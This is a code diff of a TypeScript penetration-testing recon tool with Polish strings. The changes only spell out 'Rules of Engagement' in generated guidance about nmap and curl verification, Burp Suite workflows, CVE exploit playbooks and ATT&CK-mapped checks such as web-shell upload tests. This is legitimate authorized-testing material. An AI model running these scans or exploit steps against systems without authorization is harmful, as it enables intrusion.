@@ -1747,7 +1747,7 @@ function enrichShodanCard(facts: Facts, cards: Card[]): void {
     const burp = sorted.slice(0, 10).map(id => {
       const m = metaOf(id);
       const links = facts.exploitPoCs?.[id] || [];
-      const tip = links.length ? burpTipFor(links[0], `${m?.title || ""} ${(m?.description || "").slice(0, 300)}`) : "Burp: potwierdź wersję usługi w Repeaterze (nagłówek lub treść odpowiedzi), a następnie odtwórz żądanie z PoC 1:1 w Repeaterze; Intruder uruchamiaj tylko na parametrze wskazanym w PoC (w granicach RoE).";
+      const tip = links.length ? burpTipFor(links[0], `${m?.title || ""} ${(m?.description || "").slice(0, 300)}`) : "Burp: potwierdź wersję usługi w Repeaterze (nagłówek lub treść odpowiedzi), a następnie odtwórz żądanie z PoC 1:1 w Repeaterze; Intruder uruchamiaj tylko na parametrze wskazanym w PoC (w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE)).";
       return `• ${id}${m?.kev ? " 🔥KEV" : ""}${m?.cvss !== undefined ? ` CVSS ${m.cvss}` : ""} — ${tip}`;
     });
     upsertRow(card, "🧪 CVE z Shodana — jak testować w Burp (per CVE → akcja → dowód)", `${burp.join("\n")}\nDowód: żądanie i odpowiedź z Repeatera + czas + banner wersji usługi; przy KEV dołącz wynik działania modułu MSF (check), jeśli moduł istnieje.`, false);
@@ -1783,7 +1783,7 @@ function enrichShodanCard(facts: Facts, cards: Card[]): void {
       `curl -skI https://${host}/ · curl -skI http://${ipS}/ · whatweb https://${host}/`,
       `Shodan (pełne dane): https://www.shodan.io/host/${encodeURIComponent(ipS)} · Censys: https://search.censys.io/hosts/${encodeURIComponent(ipS)}`,
     ];
-    upsertRow(card, "⌨️ Weryfikacja Shodana na żywo (banner → wersja → CVE/PoC → dowód)", `${cmds.join("\n")}\nShodan InternetDB to pasywna migawka — każdy port i CVE potwierdź własnym skanem w granicach RoE (najpierw banner, bez agresywnych skryptów).`);
+    upsertRow(card, "⌨️ Weryfikacja Shodana na żywo (banner → wersja → CVE/PoC → dowód)", `${cmds.join("\n")}\nShodan InternetDB to pasywna migawka — każdy port i CVE potwierdź własnym skanem w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE) (najpierw banner, bez agresywnych skryptów).`);
   }
 }
 /** CISA KEV — pełny, publiczny feed (JSON, bez klucza). Cache w pamięci między skanami; dopasowanie po CVE ID. */
@@ -2633,7 +2633,7 @@ async function addRoutingHistoryIntel(ip: string, facts: Facts, out: Card[]): Pr
       `curl -sk 'https://stat.ripe.net/data/prefix-overview/data.json?resource=${encodeURIComponent(ip)}' | head -c 800`,
       `curl -sk 'https://stat.ripe.net/data/routing-status/data.json?resource=${encodeURIComponent(ip)}' | head -c 800`,
       `curl -sk 'https://stat.ripe.net/data/looking-glass/data.json?resource=${encodeURIComponent(ip)}' | head -c 1200`,
-      `traceroute -n -w 2 -q 1 ${ip} · mtr -rwc 3 ${ip} (tylko w RoE; bez floodingu)`,
+      `traceroute -n -w 2 -q 1 ${ip} · mtr -rwc 3 ${ip} (tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); bez floodingu)`,
       `https://bgp.he.net/ip/${encodeURIComponent(ip)} · https://bgp.tools/ip/${encodeURIComponent(ip)} · https://stat.ripe.net/${encodeURIComponent(ip)}`,
       `Dla prefiksu ${prefixOrIp}: https://bgp.he.net/${encodeURIComponent(prefixOrIp)} · https://bgp.tools/prefix/${encodeURIComponent(prefixOrIp)} (porównaj originy i AS-path z różnych collectorów)`,
     ];
@@ -3146,7 +3146,7 @@ async function addOtxIntel(ip: string, facts: Facts, out: Card[]): Promise<void>
       });
       const related = hostnames.filter(h => base && (h.toLowerCase() === base || h.toLowerCase().endsWith(`.${base}`)));
       const corr: string[] = [];
-      if (related.length) corr.push(`Hosty w domenie celu (${related.length}): ${related.slice(0, 25).join(", ")}${related.length > 25 ? " …" : ""} — porównaj z listą subdomen z CT/DNS brute; brakujące nazwy dodaj do zakresu testów (jeśli RoE obejmuje subdomeny).`);
+      if (related.length) corr.push(`Hosty w domenie celu (${related.length}): ${related.slice(0, 25).join(", ")}${related.length > 25 ? " …" : ""} — porównaj z listą subdomen z CT/DNS brute; brakujące nazwy dodaj do zakresu testów (jeśli uzgodniony zakres testu (Rules of Engagement, czyli RoE) obejmuje subdomeny).`);
       if (outside.length) corr.push(`Hosty poza domeną celu / nierozpoznane (${outside.length}): ${outside.slice(0, 30).join(", ")}${outside.length > 30 ? " …" : ""} — mogą wskazywać współdzielony hosting, parkowanie domen, stary właściciel IP lub inne usługi na tym adresie; NIE testuj ich bez rozszerzenia zakresu.`);
       if (facts.hostname && !hostnames.includes(facts.hostname)) corr.push(`Bieżący host ${facts.hostname} nie występuje w historycznym passive DNS — możliwa migracja/usunięcie rekordu; potwierdź dig +short A ${facts.hostname}.`);
       if (corr.length) rows.push({ k: "🔗 Korelacja wskaźników — passive DNS vs domena celu", v: corr.join("\n") });
@@ -3191,7 +3191,7 @@ async function addOtxIntel(ip: string, facts: Facts, out: Card[]): Promise<void>
     const hostRef = facts.hostname || ip;
     const steps: string[] = [
       `1. Potwierdź bieżącą własność IP: dig +short -x ${ip} · whois ${ip} · curl -sk https://stat.ripe.net/data/prefix-overview/data.json?resource=${encodeURIComponent(ip)} — porównaj ASN/organizację z kartą RIPEstat.`,
-      `2. Zweryfikuj żywe usługi na IP: nmap -sV -Pn -p ${(facts.openPorts || []).slice(0, 30).join(",") || "80,443"} ${ip} (tylko w RoE; najpierw banner) i porównaj z historycznymi portami HTTP z OTX (${facts.otxHttpCount || 0}).`,
+      `2. Zweryfikuj żywe usługi na IP: nmap -sV -Pn -p ${(facts.openPorts || []).slice(0, 30).join(",") || "80,443"} ${ip} (tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); najpierw banner) i porównaj z historycznymi portami HTTP z OTX (${facts.otxHttpCount || 0}).`,
     ];
     if (facts.otxHttp?.length) steps.push(`3. Historia HTTP OTX wskazuje ${facts.otxHttp.length} skanów — sprawdź, czy wskazane porty/ścieżki (phpinfo, panele, listingi) nadal odpowiadają: curl -skI http://${ip}:<port>/; jeśli nie — odnotuj jako zmianę infrastruktury.`);
     else steps.push("3. Brak historii HTTP w OTX — oprzyj się na własnym bannerze (nmap -sV/curl) i certyfikacie TLS.");
@@ -3374,7 +3374,7 @@ async function addOtxDomainIntel(hostname: string, facts: Facts, out: Card[]): P
       const notYetKnown = inScope.filter(h => !known.has(h));
       const corr: string[] = [];
       corr.push(`Hosty w domenie (${inScope.length}): ${inScope.slice(0, 25).join(", ") || "—"}${inScope.length > 25 ? " …" : ""}`);
-      if (notYetKnown.length) corr.push(`Nowe nazwy w domenie, których nie było w CT/DNS brute (${notYetKnown.length}): ${notYetKnown.slice(0, 20).join(", ")} — dodaj do zakresu testów, jeśli RoE obejmuje subdomeny; sprawdź, czy nie są porzucone (dig +short CNAME <host>).`);
+      if (notYetKnown.length) corr.push(`Nowe nazwy w domenie, których nie było w CT/DNS brute (${notYetKnown.length}): ${notYetKnown.slice(0, 20).join(", ")} — dodaj do zakresu testów, jeśli uzgodniony zakres testu (Rules of Engagement, czyli RoE) obejmuje subdomeny; sprawdź, czy nie są porzucone (dig +short CNAME <host>).`);
       if (outScope.length) corr.push(`Hosty poza domeną (${outScope.length}): ${outScope.slice(0, 25).join(", ")}${outScope.length > 25 ? " …" : ""} — mogą należeć do CDN/hostingu lub byłych właścicieli; nie testuj bez rozszerzenia zakresu.`);
       const currentIps = uniq([facts.ip || "", ...(facts.commonSubdomains || []).flatMap(h => h.ips)].filter(Boolean));
       const historicalOnlyIps = allIps.filter(ip => !currentIps.includes(ip));
@@ -3426,7 +3426,7 @@ async function addOtxDomainIntel(hostname: string, facts: Facts, out: Card[]): P
       `3. Zweryfikuj certyfikat TLS (SAN ujawnia inne hosty): openssl s_client -connect ${hostname}:443 -servername ${hostname} </dev/null 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName.`,
       `4. Przejrzyj passive DNS (${facts.otxPassiveCount || 0} wpisów) pod kątem hostów w domenie spoza CT/DNS brute oraz historycznych IP; dla każdego nowego hosta: dig +short CNAME <host> i sprawdź, czy nie jest dangling.`,
       `5. Jeśli w pulsach są malware/adwersarze (${malFamilies.length}/${adversaries.length}): skoreluj IOC z logami DNS/proxy/EDR i sprawdź, czy domena nie została przejęta lub nie hostuje phishingu (formularze logowania, przekierowania, świeże poddomeny).`,
-      `6. Sprawdź URL-e z OTX wymagające uwagi (${facts.otxUrlCount || 0} URL-i) — czy ścieżki admin/login/backup nadal odpowiadają; tylko odczyt w RoE, bez pobierania danych.`,
+      `6. Sprawdź URL-e z OTX wymagające uwagi (${facts.otxUrlCount || 0} URL-i) — czy ścieżki admin/login/backup nadal odpowiadają; tylko odczyt w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), bez pobierania danych.`,
       "7. Udokumentuj: źródło i datę pulsu, obserwowane IOC, wynik weryfikacji na żywo oraz różnicę historyczny vs bieżący.",
     ];
     if (falsePositive.length) steps.splice(1, 0, `⚠️ Uwaga poza numeracją kroków — OTX false positive: ${falsePositive.slice(0, 4).join(" · ")} — najpierw wyjaśnij, które obserwacje są błędne, zanim oprzesz raport na pulsach.`);
@@ -3784,7 +3784,7 @@ async function addDnsblIntel(ip: string, hostname: string | undefined, facts: Fa
       if (listedChecks.some(c => c.kind === "IP")) impact.push("Wpisy IP: mogą blokować dostarczanie poczty z tego adresu, wpływać na reputację usług i powodować odrzucanie połączeń przez filtry — sprawdź logi poczty, formularzy i nieudanych logowań, czy host nie jest źródłem spamu lub nie został przejęty.");
       if (listedChecks.some(c => c.kind === "Domena")) impact.push("Wpisy domenowe: dotyczą reputacji domeny/URI (phishing, malware, spam) — sprawdź treść strony, formularze, przekierowania i historię DNS; wpis nie musi oznaczać, że cała witryna jest złośliwa, ale wymaga wyjaśnienia.");
       if (criticalListed.length) impact.push(`Priorytet: ${criticalListed.map(c => c.name).join(", ")} — najwyższa istotność; najpierw wyjaśnij przyczynę, potem delisting.`);
-      impact.push("Kolejność: 1) wyjaśnij przyczynę (logi poczty/formularzy/nieudanych logowań, skan hosta w RoE), 2) usuń przyczynę i zabezpiecz usługi, 3) złóż wniosek o delisting do każdej listy osobno (linki niżej), 4) monitoruj ponowne wpisy przez co najmniej kilka dni.");
+      impact.push("Kolejność: 1) wyjaśnij przyczynę (logi poczty/formularzy/nieudanych logowań, skan hosta w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)), 2) usuń przyczynę i zabezpiecz usługi, 3) złóż wniosek o delisting do każdej listy osobno (linki niżej), 4) monitoruj ponowne wpisy przez co najmniej kilka dni.");
     } else if (unresolved.length) {
       impact.push(`Brak potwierdzonych wpisów, ale ${unresolved.length} list nie dało rozstrzygającego wyniku — nie uznawaj adresu/domeny za czyste bez weryfikacji własnym resolverem lub panelem operatora.`);
     } else {
@@ -3908,7 +3908,7 @@ function addPortIntel(facts: Facts, out: Card[]): void {
   if (critical.some(e => e.category === "Pliki / udostępnianie")) actions.push("Sprawdź anonimowy dostęp do FTP/NFS/SMB/iSCSI i ogranicz eksporty.");
   if (critical.some(e => e.category === "Windows / Active Directory")) actions.push("SMB/RPC/LDAP powinny być widoczne tylko w sieci wewnętrznej — sprawdź reguły firewalla i zakres źródeł, z których usługi są osiągalne.");
   if (urls.length) actions.push("Dla portów web sprawdź wersje aplikacji, nagłówki bezpieczeństwa i panel administracyjny.");
-  actions.push("Porty pochodzą z pasywnych danych Shodana (InternetDB) — potwierdź je własnym skanem (np. nmap -sV -Pn -p ...) w granicach RoE, zanim wyciągniesz wnioski.");
+  actions.push("Porty pochodzą z pasywnych danych Shodana (InternetDB) — potwierdź je własnym skanem (np. nmap -sV -Pn -p ...) w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE), zanim wyciągniesz wnioski.");
   const criticalCount = entries.filter(e => e.risk === "critical").length;
   const highCount = entries.filter(e => e.risk === "high").length;
   const mediumCount = entries.filter(e => e.risk === "medium").length;
@@ -3931,7 +3931,7 @@ function addPortIntel(facts: Facts, out: Card[]): void {
   const tlsEntries = entries.filter(e => isTlsPort(e.port) || /TLS|SSL|HTTPS|SMTPS|IMAPS|POP3S|LDAPS/i.test(e.service));
   if (tlsEntries.length) rows.push({ k: "Porty szyfrowane (TLS)", v: tlsEntries.map(e => `${portLabel(e.port)}`).join(" · ") + "\nSprawdź wersję TLS, ważność certyfikatu, SNI i obsługę HSTS. Nie zakładaj, że port z TLS ma poprawną konfigurację." });
   const fullNmap = `nmap -sV -sC -Pn -p ${entries.map(e => e.port).join(",")} ${cmdHost}`;
-  rows.push({ k: "Pełna komenda nmap", v: `${fullNmap}\nDla usług TLS dodaj --script ssl-enum-ciphers,ssl-cert. Dla HTTP/HTTPS: --script http-title,http-headers,http-methods. Skanuj wyłącznie cele objęte zakresem i uprawnieniami (RoE).` });
+  rows.push({ k: "Pełna komenda nmap", v: `${fullNmap}\nDla usług TLS dodaj --script ssl-enum-ciphers,ssl-cert. Dla HTTP/HTTPS: --script http-title,http-headers,http-methods. Skanuj wyłącznie cele objęte zakresem i uprawnieniami (Rules of Engagement, czyli RoE).` });
   if (facts.portDetails?.length) {
     const matched = entries.filter(e => facts.portDetails!.some(d => d.port === e.port && d.product)).map(e => {
       const d = facts.portDetails!.find(x => x.port === e.port)!;
@@ -3993,7 +3993,7 @@ function addPortIntel(facts: Facts, out: Card[]): void {
       const d = facts.portDetails?.find(x => x.port === e.port);
       const prod = d?.product ? `${d.product}${d.version ? ` ${d.version}` : ""}` : e.service;
       const web = isHttpPort(e.port);
-      return `${i + 1}. ${e.port}/tcp ${e.service}${d?.product ? ` (${prod})` : ""} [${PORT_RISK_LABEL[e.risk]}]\n   1) banner/wersja: ${testCmd(e)}\n   2) ${web ? "web: " + (webCmd || `curl -skI http://${hostP}:${e.port}/`) : "sprawdź, czy usługa wymaga uwierzytelnienia (tylko odczyt w RoE; bez brute-force)"}\n   3) dopasuj CVE/EOL i PoC z tabeli powyżej; dowód: banner + odpowiedź/status`;
+      return `${i + 1}. ${e.port}/tcp ${e.service}${d?.product ? ` (${prod})` : ""} [${PORT_RISK_LABEL[e.risk]}]\n   1) banner/wersja: ${testCmd(e)}\n   2) ${web ? "web: " + (webCmd || `curl -skI http://${hostP}:${e.port}/`) : "sprawdź, czy usługa wymaga uwierzytelnienia (tylko odczyt w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); bez brute-force)"}\n   3) dopasuj CVE/EOL i PoC z tabeli powyżej; dowód: banner + odpowiedź/status`;
     });
     rows.push({ k: "🗺️ Kolejność weryfikacji portów (1 → N): banner → uwierzytelnienie/wersja → CVE/PoC → dowód", v: orderLines.join("\n") + (entries.length > orderLines.length ? `\n… (+${entries.length - orderLines.length} dalszych portów — pełna lista w „Porty szczegółowo”)` : "") });
     void fullNmap;
@@ -5028,14 +5028,14 @@ function cveExploitPlaybookHtml(f: Facts): string {
       ? burpTipFor(firstDl, `${meta?.title || ""} ${(meta?.description || "").slice(0, 300)}`)
       : "Repeater: najpierw potwierdź wersję (nagłówek/plik), potem odtwórz żądanie z PoC 1:1; parametr z payloadem testuj w Intruderze tylko z małą, kontrolowaną listą; ruch msfconsole przepuszczaj przez proxy Burpa.";
     block += `<br>&nbsp;&nbsp;🧰 <b>Burp:</b> ${esc(burpTip)}`;
-    block += `<br>&nbsp;&nbsp;📋 <b>Krok po kroku:</b> 1) Potwierdź wersję aplikacji (nmap -sV/whatweb/plik readme) — banner to hipoteza. 2) Otwórz bezpośredni link PoC powyżej i przeczytaj warunki wstępne (uwierzytelnienie, konfiguracja, wpływ na cel). 3) Najpierw test nieinwazyjny: <code>nmap --script vuln</code>/check modułu MSF/nuclei (jeśli szablon istnieje) lub żądanie w Repeaterze zgodne z PoC. 4) Pełny exploit uruchom najpierw na kopii/labie; na produkcji tylko w granicach RoE. 5) Zapisz dowód: żądanie + odpowiedź + czas + konto testowe + komendę terminala.`;
+    block += `<br>&nbsp;&nbsp;📋 <b>Krok po kroku:</b> 1) Potwierdź wersję aplikacji (nmap -sV/whatweb/plik readme) — banner to hipoteza. 2) Otwórz bezpośredni link PoC powyżej i przeczytaj warunki wstępne (uwierzytelnienie, konfiguracja, wpływ na cel). 3) Najpierw test nieinwazyjny: <code>nmap --script vuln</code>/check modułu MSF/nuclei (jeśli szablon istnieje) lub żądanie w Repeaterze zgodne z PoC. 4) Pełny exploit uruchom najpierw na kopii/labie; na produkcji tylko w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE). 5) Zapisz dowód: żądanie + odpowiedź + czas + konto testowe + komendę terminala.`;
     if (osv.length) {
       const idsTxt = uniq(osv.map(o => `${o.id} (${o.ecosystem}:${o.pkg})`)).slice(0, 4).join(" · ");
       block += `<br>&nbsp;&nbsp;📦 <b>OSV.dev:</b> ${esc(idsTxt)}${osvRefs.length ? ` · referencje: ${osvRefs.slice(0, 4).map(r => linkHtml(r.url, r.type || "advisory/patch")).join(" · ")}` : ""}`;
     }
     blocks.push(block);
   }
-  const intro = `Dla każdego CVE (max 8) poniżej: opis, dopasowanie do wykrytej aplikacji/wersji, bezpośrednie pobrania zweryfikowanych PoC/exploitów (Exploit-DB, GitHub PoC, moduły MSF, Rapid7), wyszukiwarki payloadów, użycie w Burpie i konkretna kolejność testu. Linki ⤓ prowadzą do pobrania payloadu; 🔎 to wyszukiwarki (nie potwierdzony exploit). Najpierw potwierdź wersję, potem testuj nieinwazyjnie, pełny PoC tylko w RoE/labie.`;
+  const intro = `Dla każdego CVE (max 8) poniżej: opis, dopasowanie do wykrytej aplikacji/wersji, bezpośrednie pobrania zweryfikowanych PoC/exploitów (Exploit-DB, GitHub PoC, moduły MSF, Rapid7), wyszukiwarki payloadów, użycie w Burpie i konkretna kolejność testu. Linki ⤓ prowadzą do pobrania payloadu; 🔎 to wyszukiwarki (nie potwierdzony exploit). Najpierw potwierdź wersję, potem testuj nieinwazyjnie, pełny PoC tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE) lub w labie.`;
   return `${esc(intro)}<br><br>${blocks.join("<br><br>")}`;
 }
 /** Zwięzła lista podatności pakietów open-source z OSV.dev (CVE/GHSA, wersja, poprawka, referencje). */
@@ -5068,10 +5068,10 @@ function burpSetupGuide(f: Facts): string {
     `2. Zakres (Target → Scope): dodaj ${host} oraz *.${base} (jeśli zakres obejmuje subdomeny); włącz „Use suite scope” w Proxy i Repeaterze. Do scope dodaj też porty ze skanu: ${(f.openPorts || []).slice(0, 20).join(", ") || "80, 443"}.`,
     `3. Proxy: Proxy → Proxy settings → listener 127.0.0.1:8080; przeglądarka przez proxy + zainstaluj certyfikat Burpa (http://burp). Włącz Intercept tylko na czas logowania/formularzy; na co dzień pracuj na HTTP history.`,
     `4. Mapowanie celu: przejdź stronę ręcznie (HTTP i HTTPS, także przekierowania), uruchom ewentualny crawler w scope, a następnie w Site map oznacz kolorem: czerwony = CVE/KEV/panel, żółty = hipoteza (CORS, cookies, endpointy), zielony = odczyt baseline.`,
-    `5. Sesja i role: utwórz dwa konta testowe (A i B) zgodnie z RoE. Proxy → Sessions → Session handling rules → makro logowania (np. POST na formularz logowania) + „Update cookie/token”; dla tokenów JWT użyj BApp JWT Editor. Bez drugiego konta testuj tylko wymuszenie uwierzytelnienia (usunięcie tokenu/cookie).`,
+    `5. Sesja i role: utwórz dwa konta testowe (A i B) zgodnie z uzgodnionym zakresem testu (Rules of Engagement, czyli RoE). Proxy → Sessions → Session handling rules → makro logowania (np. POST na formularz logowania) + „Update cookie/token”; dla tokenów JWT użyj BApp JWT Editor. Bez drugiego konta testuj tylko wymuszenie uwierzytelnienia (usunięcie tokenu/cookie).`,
     `6. Repeater: dla każdego ustalenia z tego skanu wyślij żądanie 1:1 (payload z PoC tylko w miejsce wskazane w PoC). Zapisuj żądanie i odpowiedź (Save items), dodawaj czas wykonania i komentarz. Intruder/Turbo Intruder uruchamiaj dopiero po potwierdzeniu parametru w Repeaterze i tylko z małą listą.`,
-    `7. Collaborator: dla parametrów URL/host/plik/webhook w endpointach (${(f.pageInfo?.endpoints || []).length} z JS) podstaw adres Collaboratora i obserwuj DNS/HTTP. Collaborator Everywhere automatycznie wstrzykuje payloady OOB w nagłówki — włącz tylko w granicach RoE.`,
-    `8. Cookies/Sequencer: dla cookies sesyjnych sprawdź flagi Secure/HttpOnly/SameSite/Domain i rotację po logowaniu; Sequencer służy do oceny losowości tokenu sesyjnego (próbka w RoE, bez obciążania produkcji).`,
+    `7. Collaborator: dla parametrów URL/host/plik/webhook w endpointach (${(f.pageInfo?.endpoints || []).length} z JS) podstaw adres Collaboratora i obserwuj DNS/HTTP. Collaborator Everywhere automatycznie wstrzykuje payloady OOB w nagłówki — włącz tylko w granicach uzgodnionego zakresu testu (Rules of Engagement, czyli RoE).`,
+    `8. Cookies/Sequencer: dla cookies sesyjnych sprawdź flagi Secure/HttpOnly/SameSite/Domain i rotację po logowaniu; Sequencer służy do oceny losowości tokenu sesyjnego (próbka w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), bez obciążania produkcji).`,
     `9. Logger++: włącz logowanie żądań i odpowiedzi z filtrami po statusie 401/403/500, rozmiarze odpowiedzi i parametrach; eksportuj trafienia jako dowód. Nie loguj pełnych sekretów — redaguj wartości w raporcie.`,
     `10. BApps (Extensions → BApp Store): ${uniq(bapps).join("; ")}. Po instalacji skonfiguruj Autorize (nagłówek/cookie sesji B) i dodaj scope.`,
     `11. Dowody: każde ustalenie = żądanie + odpowiedź + komentarz (data, godzina, konto testowe) + komenda z terminala, jeśli była użyta. Na końcu: Burp → Save items / eksport do raportu.`,
@@ -5086,9 +5086,9 @@ const SUBDOMAIN_PATTERNS: Array<{ re: RegExp; category: string; priority: number
   { re: /^(dev|develop|development|staging|stage|test|testing|qa|uat|preprod|pre|sandbox|demo|beta|alpha|old|legacy|backup)/i, category: "Środowiska nieprodukcyjne", priority: 2, test: "Sprawdź, czy środowisko jest publiczne, czy ma inne dane/logowanie niż produkcja, czy nie ujawnia stack trace/debugowania i czy nie jest porzucone (dangling CNAME)." },
   { re: /^(api|api-|apiv|rest|graphql|gateway|ws|websocket|socket|grpc|swagger|openapi|docs|developer|developers)/i, category: "API / dokumentacja", priority: 2, test: "Pobierz /swagger, /openapi.json, /api-docs, /graphql; sprawdź autoryzację per endpoint, IDOR/BOLA, rate limiting i wersjonowanie; Burp Autorize." },
   { re: /^(vpn|remote|rdp|ssh|citrix|remoteaccess|ztna|globalprotect|anyconnect|fortinet|pulse|sso|auth|login|idp|adfs|okta|keycloak)/i, category: "Dostęp zdalny / tożsamość", priority: 1, test: "Zidentyfikuj produkt i wersję (nmap -sV, certyfikat TLS, nagłówki), sprawdź MFA, aktualność i znane CVE; bez brute-force i bez testów DoS." },
-  { re: /^(mail|webmail|smtp|imap|pop|autodiscover|autoconfig|mx|owa|exchange|roundcube|zimbra|postfix|mailgun)/i, category: "Poczta", priority: 2, test: "Sprawdź SPF/DKIM/DMARC dla subdomeny, wersję webmaila/Exchange, przekierowania i otwarty relay (tylko odczyt w RoE)." },
-  { re: /^(git|svn|hg|repo|repository|code|source|build|artifactory|maven|npm|pypi)/i, category: "Repozytoria / artefakty", priority: 2, test: "Sprawdź, czy repozytorium/artefakty są publiczne (odczyt tylko w RoE), czy nie ma sekretów w historii i czy nie da się anonimowo wgrać ani wypchnąć kodu (push)." },
-  { re: /^(cdn|static|assets|img|images|media|files|download|uploads|storage|s3|blob)/i, category: "Zasoby / storage", priority: 3, test: "Sprawdź listing katalogów, otwarte buckety/kontery (anonimowy odczyt tylko w RoE), nagłówki cache i ewentualne source mapy." },
+  { re: /^(mail|webmail|smtp|imap|pop|autodiscover|autoconfig|mx|owa|exchange|roundcube|zimbra|postfix|mailgun)/i, category: "Poczta", priority: 2, test: "Sprawdź SPF/DKIM/DMARC dla subdomeny, wersję webmaila/Exchange, przekierowania i otwarty relay (tylko odczyt w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE))." },
+  { re: /^(git|svn|hg|repo|repository|code|source|build|artifactory|maven|npm|pypi)/i, category: "Repozytoria / artefakty", priority: 2, test: "Sprawdź, czy repozytorium/artefakty są publiczne (odczyt tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)), czy nie ma sekretów w historii i czy nie da się anonimowo wgrać ani wypchnąć kodu (push)." },
+  { re: /^(cdn|static|assets|img|images|media|files|download|uploads|storage|s3|blob)/i, category: "Zasoby / storage", priority: 3, test: "Sprawdź listing katalogów, otwarte buckety/kontery (anonimowy odczyt tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)), nagłówki cache i ewentualne source mapy." },
   { re: /^(db|database|mysql|postgres|postgresql|mongo|mongodb|redis|elastic|elasticsearch|kafka|rabbitmq|mssql|oracle|phpmyadmin)/i, category: "Bazy danych / middleware", priority: 1, test: "Potwierdź port i wersję (nmap -sV), sprawdź czy wymaga uwierzytelnienia; przy braku uwierzytelnienia nie pobieraj danych — zgłoś ryzyko i udokumentuj je bannerem usługi." },
   { re: /^(internal|intranet|corp|office|extranet|partner|partners|b2b|supplier|hr|erp|crm|sap|sharepoint|owa)/i, category: "Aplikacje biznesowe / wewnętrzne", priority: 2, test: "Sprawdź, czy aplikacja wewnętrzna jest przypadkiem publiczna; zidentyfikuj produkt/wersję, metodę logowania i SSO; przetestuj autoryzację ról kontami testowymi." },
   { re: /^(portal|app|my|secure|account|accounts|auth|login|signin|sso|oauth|id|profile|user|members)/i, category: "Portal użytkownika / logowanie", priority: 2, test: "Przejrzyj przepływy rejestracji, resetu hasła, MFA i SSO; sprawdź cookies sesyjne, rotację tokenów, enumerację kont i nagłówki cache stron logowania." },
@@ -5101,7 +5101,7 @@ function subdomainPatternFor(name: string): { category: string; priority: number
 }
 /** Mapowanie technik ATT&CK (np. T1190) na czytelny opis i praktyczną czynność weryfikacyjną. */
 const ATTACK_ID_INFO: Record<string, { name: string; note: string }> = {
-  T1595: { name: "Active Scanning", note: "skanowanie aktywne tylko w RoE; potwierdź wersje nmap -sV/nuclei" },
+  T1595: { name: "Active Scanning", note: "skanowanie aktywne tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE); potwierdź wersje nmap -sV/nuclei" },
   "T1595.002": { name: "Vulnerability Scanning", note: "nuclei/msf check po potwierdzeniu wersji, bez skanów destrukcyjnych" },
   T1592: { name: "Gather Victim Host Information", note: "fingerprint nagłówków, certyfikatów i technologii" },
   T1590: { name: "Gather Victim Network Information", note: "DNS/BGP/CT — mapa infrastruktury" },
@@ -5109,7 +5109,7 @@ const ATTACK_ID_INFO: Record<string, { name: string; note: string }> = {
   T1589: { name: "Gather Victim Identity Information", note: "e-maile w HTML, WHOIS, security.txt" },
   T1190: { name: "Exploit Public-Facing Application", note: "CVE z PoC/KEV: najpierw sprawdź w labie, a potem wyślij pojedyncze żądanie 1:1 z payloadem z PoC w Repeaterze" },
   T1133: { name: "External Remote Services", note: "VPN/RDP/SSH/panel — sprawdź MFA, allowlistę i wersję" },
-  T1078: { name: "Valid Accounts", note: "konta testowe, MFA, enumeracja kont, domyślne hasła tylko w RoE" },
+  T1078: { name: "Valid Accounts", note: "konta testowe, MFA, enumeracja kont, domyślne hasła tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE)" },
   T1110: { name: "Brute Force", note: "kontrolowana mała seria prób (rate limit/lockout), bez słowników" },
   T1552: { name: "Unsecured Credentials", note: "sekrety w HTML/JS/source mapach — gitleaks, rotacja" },
   "T1552.001": { name: "Credentials In Files", note: "sekrety w plikach i source mapach — przeszukaj JS/HTML" },
@@ -5117,7 +5117,7 @@ const ATTACK_ID_INFO: Record<string, { name: string; note: string }> = {
   "T1550.001": { name: "Application Access Token", note: "JWT/OAuth/SAML — alg=none, key confusion, scope, rotacja" },
   T1059: { name: "Command and Scripting Interpreter", note: "RCE/command injection — kontrolowany marker, pełne PoC tylko na kopii" },
   T1505: { name: "Server Software Component", note: "wtyczki/komponenty serwera — wersje i CVE" },
-  "T1505.003": { name: "Web Shell", note: "unrestricted upload — kontrolny plik tylko w RoE, usuń po teście" },
+  "T1505.003": { name: "Web Shell", note: "unrestricted upload — kontrolny plik tylko w uzgodnionym zakresie testu (Rules of Engagement, czyli RoE), usuń po teście" },
   T1566: { name: "Phishing", note: "SPF/DKIM/DMARC — oceń ryzyko spoofingu, nie wysyłaj wiadomości" },
   T1584: { name: "Compromise Infrastructure", note: "takeover lub dangling CNAME/NS: zweryfikuj, czy wskazany zasób nadal należy do organizacji, zanim uznasz go za przejęty" },
   "T1584.001": { name: "Domains", note: "dangling CNAME/delegacje NS — sprawdź, czy nazwa jest zwolniona" },
@@ -5126,7 +5126,7 @@ const ATTACK_ID_INFO: Record<string, { name: string; note: string }> = {
   T1087: { name: "Account Discovery", note: "enumeracja użytkowników (np. WordPress /wp-json/wp/v2/users, ?author=1)" },
   T1213: { name: "Data from Information Repositories", note: "publiczne bazy/API — test tylko odczytem, bez eksportu danych" },
   T1071: { name: "Application Layer Protocol", note: "kontekst C2 z OTX — skoreluj IOC z logami DNS/proxy/EDR" },
-  T1598: { name: "Phishing for Information", note: "formularze/klienci poczty — nie wysyłaj phishingu poza RoE" },
+  T1598: { name: "Phishing for Information", note: "formularze/klienci poczty — nie wysyłaj phishingu poza uzgodnionym zakresem testu (Rules of Engagement, czyli RoE)" },
   T1608: { name: "Stage Capabilities", note: "hosting/zależności CDN — sprawdź SRI i integralność zasobów" },
 };
 function attackIdLabel(id: string): string {
@@ -5170,7 +5170,7 @@ function owaspTop10Checklist(f: Facts): string[] {
     ...(f.pageInfo?.forms ? [`${f.pageInfo.forms} formularzy (${f.pageInfo.passwordForms || 0} z hasłem)`] : []),
